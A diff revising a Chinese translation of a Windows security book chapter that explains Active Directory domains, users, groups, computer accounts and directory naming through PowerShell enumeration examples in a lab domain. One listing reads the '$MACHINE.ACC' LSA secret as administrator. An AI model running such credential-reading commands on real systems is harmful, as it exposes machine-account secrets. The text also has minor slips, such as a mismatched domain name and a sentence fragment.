+LDAP 的设计受到 X.500 目录服务模型的影响。X.500 定义了目录信息树、对象名称及目录访问等概念；LDAP 提供了更轻量的网络访问协议。X.509 证书格式也与 X.500 命名和目录概念有历史联系，但证书编码与 LDAP 目录查询是不同的技术。
+
+
+### 探索 Active Directory 域与 PowerShell
+
+让我们从域配置的高层概览开始探索 Active Directory。图 11-1 展示了一个示例林（当然，你的配置可能有所不同）。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure11-1.webp)
+
+图 11-1：一个 Windows 林示例
+
+为了探索这个林，我们将运行各种 PowerShell 命令来枚举其域、用户、组和设备。如果你想跟着操作，可以在附录 A 中找到类似域配置的设置说明。
+
+#### 远程服务器管理工具
+
+Windows 提供的 Active Directory PowerShell 模块封装了常见的目录管理操作，例如查询林、域、用户、组和计算机对象。该模块包含在远程服务器管理工具（Remote Server Administration Tools，RSAT）的 AD DS 与 AD LDS 工具功能中。域控制器通常已安装相应管理工具；管理工作站则可以按需安装 RSAT，不必为了运行这些命令而将客户端提升为域控制器。
+
+运行本章示例前，需要确认系统已安装 Active Directory PowerShell 模块。较新的 Windows 客户端版本可通过“可选功能”安装 RSAT；较旧版本的安装方式则可能不同。代码清单 11-1 使用 Windows Capability 接口查找并安装 AD DS 与 AD LDS 管理工具。实际可用的功能名称和安装方式取决于 Windows 版本及系统更新状态。
+
+
+
+
+```
+PS> $cap_name = Get-WindowsCapability -Online |
+Where-Object Name -Match 'Rsat.ActiveDirectory.DS-LDS.Tools'
+PS> Add-WindowsCapability -Name $cap_name.Name -Online
+```
+
+
+*代码清单 11-1：安装远程服务器管理工具*
+
+本节示例需要能够连接到 Active Directory 域，并使用具备相应目录读取权限的账户执行。可以在附录 A 所述的实验域中运行；如果计算机未加入域，也可以在已配置 DNS、网络连通性和适当凭据的情况下显式指定目标域控制器。
+
+#### 基本林和域信息
+
+首先收集当前连接环境中的林和域信息。代码清单 11-2 假定命令在示例林的根域 *mineral.local* 中执行，并使用当前登录凭据查询 Active Directory。若在多域或多林环境中操作，应留意命令实际连接的域控制器和查询范围。
+
+
+
+
+```
+❶ PS> $forest = Get-ADForest
+❷ PS> $forest.Domains
+mineral.local
+sales.mineral.local
+engineering.mineral.local
+
+❸ PS> $forest.GlobalCatalogs
+PRIMARYDC.mineral.local
+SALESDC.sales.mineral.local
+ENGDC.engineers.mineral.local
+
+❹ PS> Get-ADDomain | Format-List PDCEmulator, DomainSID, DNSRoot, NetBIOSName
+PDCEmulator : PRIMARYDC.mineral.local
+DomainSID   : S-1-5-21-1195776225-522706947-2538775957
+DNSRoot     : mineral.local
+NetBIOSName : MINERAL
+
+❺ PS> Get-ADDomainController | Select-Object Name, Domain
+Name      Domain
+----      ------
+PRIMARYDC mineral.local
+
+❻ PS> Get-ADTrust -Filter * | Select-Object Target, Direction, TrustType
+Target                     Direction       TrustType
+------                     ---------       ---------
+engineering.mineral.local  BiDirectional   Uplevel
+sales.mineral.local        BiDirectional   Uplevel
+```
+
+
+*代码清单 11-2：列出有关林和域的一些基本信息*
+
+首先，使用 `Get-ADForest` 获取当前林的信息❶。返回对象包含多个林级属性，其中 `Domains` 列出林中的域 DNS 名称❷；`GlobalCatalogs` 则列出承担全局编录（Global Catalog，GC）角色的域控制器❸。GC 保存本域的完整目录数据，以及林中其他域对象的部分属性集合，可用于林范围的目录搜索。
+
+随后使用 `Get-ADDomain` 查询当前域的信息❹。示例选择了四个属性。`PDCEmulator` 表示当前域中承担 PDC 模拟器操作主机角色的域控制器。传统 Windows NT 域曾采用主域控制器和备份域控制器模型；Active Directory 则允许多个域控制器共同处理目录读写和身份验证请求，不再依赖单一 PDC 作为唯一权威数据库。
+
+不过，PDC 模拟器仍承担若干重要职责。例如，域控制器在处理密码验证失败时，可以联系 PDC 模拟器检查密码是否刚刚发生更改；密码更改也会触发向 PDC 模拟器的优先复制通知。因此，PDC 模拟器对密码相关操作具有特殊地位，但不能简单说所有密码更改都必须先在 PDC 模拟器上完成。它还承担时间同步、账户锁定处理和部分旧版客户端兼容等职责。
+
+`DomainSID` 是该域中用户、组和计算机等安全主体 SID 的共同前缀，后面再附加各对象的 RID。它与第 10 章介绍的本地账户域 SID 具有相同的 SID 结构，但作用范围是整个 AD 域。`DNSRoot` 和 `NetBIOSName` 分别表示域的 DNS 名称和 NetBIOS 名称；后者用于兼容传统 Windows 命名方式。
+
+用户账户可以通过不同名称形式表示。用户主体名称（User Principal Name，UPN）通常采用 `alice@mineral.local` 的格式；传统的下级登录名（Down-Level Logon Name）则采用 `MINERAL\\alice` 的格式。两者是同一账户的不同登录名称表示方式，并不意味着账户在目录中有两份独立记录。实际登录时可使用哪种名称，取决于登录界面、认证协议及域配置。
+
+随后使用 `Get-ADDomainController` 列出当前域中的域控制器❺。本例只返回 `PRIMARYDC`。域控制器为域目录和身份验证服务提供支持；一个域可以部署多台域控制器，以提高可用性并分担请求。
+
+`Get-ADTrust` 可用于查询当前域对象所记录的信任关系❻。本例显示两个双向信任。`Uplevel` 表示对端是基于 Active Directory 的 Windows 域；`Downlevel` 则表示传统 Windows NT 域类型。`Direction` 是从当前查询域的角度解释的信任方向，`TrustType` 表示信任类别。单凭这两个字段不能完整判断父子域、快捷、外部或林信任的所有属性；查询当前域的信任对象，也不等于已经枚举整个林中的全部认证路径。
+
+#### 用户
+
+现在，我们列出存储在Active Directory服务器上的用户账户信息。我们可以使用Get-ADUser命令来实现，如代码清单 11-3所示。
+
+
+
+
+```
+PS> Get-ADUser -Filter * | Select-Object SamAccountName, Enabled, SID
+SamAccountName Enabled SID
+-------------- ------- ---
+Administrator     True S-1-5-21-1195776225-522706947-2538775957-500
+Guest            False S-1-5-21-1195776225-522706947-2538775957-501
+krbtgt           False S-1-5-21-1195776225-522706947-2538775957-502
+bob               True S-1-5-21-1195776225-522706947-2538775957-1108
+alice             True S-1-5-21-1195776225-522706947-2538775957-1110
+```
+
+
+*代码清单 11-3：显示Active Directory服务器上的用户*
+
+`Get-ADUser` 与 `Get-LocalUser` 的用途相似，但前者针对目录中的用户对象执行查询，通常需要指定 LDAP 过滤表达式或 AD PowerShell 过滤器。代码清单 11-3 使用 `-Filter *` 请求当前查询范围内的所有用户。真实企业目录可能包含大量账户，应使用筛选条件和搜索基点缩小查询范围。
+
+输出显示 `SamAccountName`、账户启用状态和 SID。域用户 SID 通常以当前域的 `DomainSID` 为前缀，最后的 RID 用于区分域内对象。需要注意，默认的 `Get-ADUser` 输出属性有限；如需其他属性，应显式使用 `-Properties` 请求。
+
+Active Directory 不会以可供 LDAP 客户端直接读取的明文属性保存用户密码。域账户的密码验证材料由目录服务以受保护的形式维护，并通过受限的认证与复制机制处理。拥有普通目录读取权限，并不意味着可以读取这些密码验证材料；但具有足够目录复制权限或能够访问域控制器备份的主体，可能获得高度敏感的凭据数据。
+
+#### 组
+
+要列出Active Directory服务器中的安全组，我们可以使用Get-ADGroup命令（代码清单 11-4）。
+
+
+
+
+```
+PS> Get-ADGroup -Filter * | Select-Object SamAccountName, SID, GroupScope
+SamAccountName    SID                                           GroupScope
+--------------    ---                                           ----------
+Administrators    S-1-5-32-544                                  DomainLocal
+Users             S-1-5-32-545                                  DomainLocal
+Guests            S-1-5-32-546                                  DomainLocal
+--snip--
+Enterprise Admins S-1-5-21-1195776225-522706947-2538775957-519  Universal
+Cert Publishers   S-1-5-21-1195776225-522706947-2538775957-517  DomainLocal
+Domain Admins     S-1-5-21-1195776225-522706947-2538775957-512  Global
+Domain Users      S-1-5-21-1195776225-522706947-2538775957-513  Global
+--snip--
+```
+
+
+*代码清单 11-4：显示Active Directory服务器上的组*
+
+输出同时包含 *BUILTIN* 域中的组（例如 *BUILTIN\\Administrators*）和当前 AD 域中的组（例如 *Enterprise Admins*）。可以通过 SID 前缀区分它们：本例的域 SID 前缀为 `S-1-5-21-1195776225-522706947-2538775957`；而 BUILTIN 组使用固定的 `S-1-5-32` 前缀。
+
+域控制器上的 `Builtin` 容器保存该域控制器所提供的内置本地组。这些组用于保护域控制器本机资源，与成员计算机各自的本地内置组不是同一份成员关系。即使组名和众所周知的 SID 相同，也不能据此推断域控制器上的成员分配会自动出现在所有域成员计算机的本地组中。域安全组最终是否进入某个访问令牌，还取决于账户所在域、组作用域、成员关系和认证过程。
+
+AD 安全组具有三种常见作用域：全局、通用和域本地。它们主要规定组成员可以来自哪些账户范围，以及组可以在哪些资源域中用于授权；作用域并不决定 LDAP 客户端能否查询该组对象。
+
+- **全局组（Global）**：通常包含同一域中的用户、计算机和全局组，可用于对其他受信任域中的资源进行授权。
+- **通用组（Universal）**：可以包含林中不同域的账户、全局组和通用组，适用于林内及满足信任条件的跨林授权。其成员关系信息会参与全局编录相关处理。
+- **域本地组（Domain Local）**：可以包含适用信任范围内的账户及其他组，主要用于授权本域中的资源。
+
+这些规则决定成员关系和授权范围，但不应将组作用域理解为资源访问权限本身。最终访问仍由目标资源的 ACL、访问令牌和请求权限共同决定。SAMR 的 Group 与 Alias 对象是另一套管理接口中的对象类型，不应与 AD 的三种组作用域直接一一对应。
+
+以默认的 *Enterprise Admins* 和 *Domain Admins* 为例。*Enterprise Admins* 定义在林根域中，默认采用通用作用域，主要用于林级管理。其成员关系受通用组规则约束；它在默认安全配置下拥有广泛的林级管理权限，但具体操作仍受目录对象 ACL、委派设置和安全保护机制约束。
+
+*Domain Admins* 则是每个域各自维护的全局安全组。其成员必须符合全局组的成员规则，默认情况下在所属域内拥有重要的管理能力。其他域可以在适用的信任与授权场景中引用该组，但不能因此认为它在其他域自动具有同等的管理员权限。需要区分组成员资格、默认权限分配和目标资源上的实际有效权限。
+
+在 SAMR 接口中，域本地组通常以 Alias 对象表示，而全局组和通用组则以 Group 对象表示。这种划分与前一章本地 SAM 中 Group 和 Alias 的区别有关，但 AD 目录本身的组作用域语义更丰富。SAMR Group 的成员操作使用域内 RID 表示成员，因此不能简单通过这组接口完成所有跨域通用组成员管理。管理 Active Directory 组时，应优先使用 AD 管理接口，例如 Active Directory PowerShell 模块或 LDAP，而不是把 SAMR 当作完整的 AD 组管理接口。
+
+你可以使用 `Get-ADGroupMember` 命令列出 Active Directory 服务器组的成员，如 代码清单 11-5 所示。
+
+
+
+
+```
+PS> Get-ADGroupMember -Identity Administrators | Select Name, objectClass
+Name              objectClass
+----              -----------
+Domain Admins     group
+Enterprise Admins group
+Administrator     user
+
+PS> Get-LocalGroupMember -Name Administrators
+ObjectClass Name                   PrincipalSource
+----------- ----                   ---------------
+Group       MINERAL\Domain Admins  ActiveDirectory
+User        MINERAL\alice          ActiveDirectory
+User        GRAPHITE\admin         Local
+User        GRAPHITE\Administrator Local
+```
+
+
+*代码清单 11-5：显示加入域后的* Administrators *组成员*
+
+第一条命令查询的是域控制器上 *BUILTIN\\Administrators* 组的成员。该组属于域控制器自己的内置组，其成员关系用于控制域控制器本机的管理权限；用户只有在以相应身份登录或访问该域控制器时，才会在目标计算机的安全上下文中体现这项成员关系。
+
+将计算机加入域后，成员计算机仍保留自己的本地组。域管理员可以把域组加入某台成员计算机的本地 *BUILTIN\\Administrators* 组。第二条命令展示的正是当前这台计算机的本地 Administrators 成员，其中包含域 *Domain Admins*、其他域主体以及本地账户。这是成员计算机常见的默认配置，但可以通过本地管理或组策略改变。域用户是否在某台计算机上获得本地管理员权限，必须检查该计算机实际的本地组成员关系和当前令牌，不能只根据其域组名称推断。
+
+#### 计算机
+
+计算机加入域时，目标域中需要存在与该计算机对应的计算机账户。计算机账户是一个独立的目录安全主体，与执行域加入操作的用户账户不同。域加入成功后，成员计算机会保存与该账户对应的机器凭据，并以计算机身份向域服务进行身份验证，例如建立 Netlogon 安全通道或访问适用的域资源。用户随后登录该计算机时，使用的则是用户自己的账户身份；机器身份验证与用户身份验证是两个独立过程。
+
+你可以使用 `Get-ADComputer` 命令列出 Active Directory 服务器上的计算机账户，如 代码清单 11-6 所示。
+
+
+
+
+```
+PS> Get-ADComputer -Filter * | Select-Object SamAccountName, Enabled, SID
+SamAccountName Enabled SID
+-------------- ------- ---
+PRIMARYDC$        True S-1-5-21-1195776225-522706947-2538775957-1000
+GRAPHITE$         True S-1-5-21-1195776225-522706947-2538775957-1104
+CINNABAR$         True S-1-5-21-1195776225-522706947-2538775957-1105
+TOPAZ$            True S-1-5-21-1195776225-522706947-2538775957-1106
+PYRITE$           True S-1-5-21-1195776225-522706947-2538775957-1109
+HEMATITE$         True S-1-5-21-1195776225-522706947-2538775957-1113
+```
+
+
+*代码清单 11-6：显示计算机账户的 SID*
+
+。这是计算机账户常见的 `sAMAccountName` 表示方式，但判断对象类型仍应结合目录对象的 `objectClass` 等属性，而不应只依赖名称后缀。计算机账户 SID 使用域 SID 作为前缀，再附加该计算机对象的 RID。成员计算机本身仍有独立的本地账户域 SID，本地 SAM 与 AD 中的计算机账户是两个不同的安全主体。
+
+计算机账户具有用于域身份验证的长期凭据，域成员通常会自动定期更新机器账户密码。默认情况下，域成员的机器账户密码更新周期为 30 天；这是系统尝试更新密码的策略周期，并不意味着域控制器会在密码满 30 天时自动禁用计算机账户。若计算机长时间离线，密码更新可能延迟；重新连接域时，能否恢复安全通道还取决于本机与域端保存的密码状态是否能够重新同步。成员计算机在本地通过受保护的 LSA Secret 等机制保存机器凭据，用户无需在每次登录时手动输入计算机账户密码。
 
 ##### 补充原理：域加入、机器身份与 Netlogon 安全通道
 
@@ -1926,7 +5720,7 @@ Kerberos 的 AS、TGS、AP 交换拥有自身的认证及密钥体系。普通�
 
 参考：[MS-NRPC：Pass-Through Authentication](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-nrpc/70697480-f285-4836-9ca7-7bb52f18c6af)、[Active Directory domain join permissions](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/active-directory-domain-join-permissions)、[计算机账户重用相关错误](https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/failure-when-you-use-an-existing-computer-account-to-join-a-domain)、[机器账户密码更新策略](https://learn.microsoft.com/en-us/windows/security/threat-protection/security-policy-settings/domain-member-disable-machine-account-password-changes)。
 
-代码清单 11-7 展示了如何使用 `Get-LsaPrivateData` 命令查询计算机的 LSA 秘密。你需要以管理员身份运行此命令。它与我们在上一章中看到的 `Get-LsaSecret` 命令类似，只是我们无需手动打开策略和秘密对象。
+代码清单 11-7 使用 `Get-LsaPrivateData` 查询名为 `$MACHINE.ACC` 的 LSA Secret。该 Secret 与本机计算机账户凭据有关。命令封装了打开 LSA 策略对象和读取 Secret 的过程，因此不必像上一章的示例那样分别打开策略句柄和秘密对象。读取此类敏感数据需要相应的本机权限；输出内容应作为凭据材料保护，不应复制到普通日志或共享位置。
 
 
 
@@ -1946,19 +5740,19 @@ PS> Get-LsaPrivateData '$MACHINE.ACC' | Out-HexDump -ShowAll
 
 *代码清单 11-7：查询 $MACHINE.ACC LSA 秘密*
 
-LSA 会混淆秘密对象的内容，因此仅读取该值不足以提取用于计算机账户的密码。
+注册表中保存的 Secret 数据经过额外保护，直接读取其字节内容并不能得到可读的计算机账户密码。需要区分 LSA Secret 的持久化表示、通过受控接口返回的值，以及计算机账户用于协议认证的密码派生材料。
 
 我们已经对 Active Directory 服务器配置进行了高层探索。现在让我们从低层查看目录的配置方式，以便理解其安全机制。
 
 ### 对象与可分辨名称
 
-虽然可以使用 ActiveDirectory 模块中的命令访问用户配置，但这些命令隐藏了 Active Directory 服务器的底层结构。实际上，目录由多个条目组成，并以层次树的形式组织，如图 11-2 所示。
+Active Directory PowerShell 模块将许多目录操作封装为高层命令，例如查询用户、组和计算机对象。但这些命令并不会改变目录本身的组织方式：AD DS 由目录条目组成，并按照命名上下文和目录树结构组织，如图 11-2 所示。理解这一结构，有助于进一步理解 LDAP 搜索、对象名称和目录访问控制。
 
 ![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure11-2.webp)
 
 图 11-2：Active Directory 服务器的结构
 
-目录中包含多种类型的条目，本节重点关注用于存储用户配置的*对象*。要引用树中的某个对象，需要使用它的*可分辨名称*（Distinguished Name，DN）。DN 在目录中必须唯一，由一个或多个*相对可分辨名称*（Relative Distinguished Name，RDN）组成，各部分之间以逗号分隔。在 Active Directory 服务器中，常见的 RDN 类型包括：
+目录中的每个条目都是一个目录对象，具有对象类和一组属性。要在目录树中定位对象，可以使用其*可分辨名称*（Distinguished Name，DN）。在给定目录命名上下文中，DN 唯一标识对象，并由一个或多个*相对可分辨名称*（Relative Distinguished Name，RDN）按层级顺序组成，各部分通常以逗号分隔。Active Directory 中常见的 RDN 属性类型包括：
 
 C　　国家/地区名称
 
@@ -1972,15 +5766,15 @@ OU　 组织单位名称
 
 ST　 州或省名称
 
-例如，目录根部的域对象❶，其 DN 为 `DC=mineral,DC=local`。其中，`DC` 表示域组件（Domain Component），每个部分对应 DNS 名称中的一个组件。组合起来，这个 DN 表示 DNS 域名 *mineral.local*。
+例如，图中域命名上下文的根对象❶，其 DN 为 `DC=mineral,DC=local`。`DC` 表示域组件（Domain Component），每个 RDN 对应 DNS 名称中的一个标签；两个组件组合起来表示域名 *mineral.local*。
 
-根对象之下是用于描述域配置的对象树。图 11-2 只展示了其中三个对象。`CN` 表示通用名称（Common Name），通常用于为对象提供一个易读的名称。`CN=Users` 对象❷包含域中的用户和组对象；另外两个对象 `CN=Builtin` 和 `CN=Computers`，则分别包含 BUILTIN 域中的组账户和计算机账户列表。
+域根对象之下包含多个用于组织目录对象的容器。图 11-2 只展示了其中几个。`CN` 表示通用名称（Common Name），常用于为对象提供易读的名称。`CN=Users`❷是一个容器对象，常见用户和组对象可以存放在其中；`CN=Builtin` 保存该域控制器的内置组对象，`CN=Computers` 则是新加入域的计算机账户常见的默认容器。管理员可以调整对象位置，因此不能假定所有用户和计算机都一定存放在这些默认容器中。
 
-要引用 Users 对象，需要使用它的完整 DN：`CN=Users,DC=mineral,DC=local`。用户对象还可以包含其他对象，但更常见的情况是，用户对象本身包含一组用于描述用户配置的属性值❸。例如，用户对象可以包含 `userPrincipalName` 属性，用于表示该用户在 Active Directory 中的 UPN。
+要定位 Users 容器，需要使用完整 DN：`CN=Users,DC=mineral,DC=local`。目录对象可以包含子对象，也可以通过属性保存自身信息。用户对象通常具有一组描述账户身份和属性的字段❸，例如 `userPrincipalName` 保存用户主体名称（UPN）。
 
-目录对象具有由系统分配的 objectGUID，用于持久标识对象。DN 则表示当前的命名位置，移动或重命名可能改变 DN，而同一对象的 objectGUID 通常保持不变。安全主体还具有 objectSid 用于授权标识；其跨域变化规则与 objectGUID 不同。不能将 LDAP 路径、实例 GUID 与安全主体 SID 混用。
+每个目录对象都有由系统分配的 `objectGUID`，用于在目录内部稳定标识该对象。DN 描述对象在目录树中的当前位置；对象被移动或重命名时，DN 可能改变，而 `objectGUID` 通常保持不变。用户、组和计算机等安全主体还具有 `objectSid`，供 Windows 安全模型识别主体并执行授权。`objectGUID`、DN 和 `objectSid` 的用途不同，不能相互替代。
 
-图中还展示配置 NC ❹ 和架构 NC ❺。两者在 DN 命名形式上与林根域存在层次关系，却分别构成独立的命名上下文和复制分区。配置 NC 保存林级配置，架构 NC 定义目录数据模型。子域 DC 同样承载这些林级分区，但其 defaultNamingContext 指向本域。
+图中还展示了配置命名上下文（Configuration NC）❹和架构命名上下文（Schema NC）❺。它们分别是独立的目录命名上下文和复制分区：Configuration NC 保存林级目录服务配置；Schema NC 定义目录对象类、属性及其约束。林中的域控制器都会承载这些林级命名上下文，同时还承载其所属域的域命名上下文。域控制器 RootDSE 中的 `defaultNamingContext` 则指向该域自己的命名上下文。
 
 #### 枚举目录对象
 
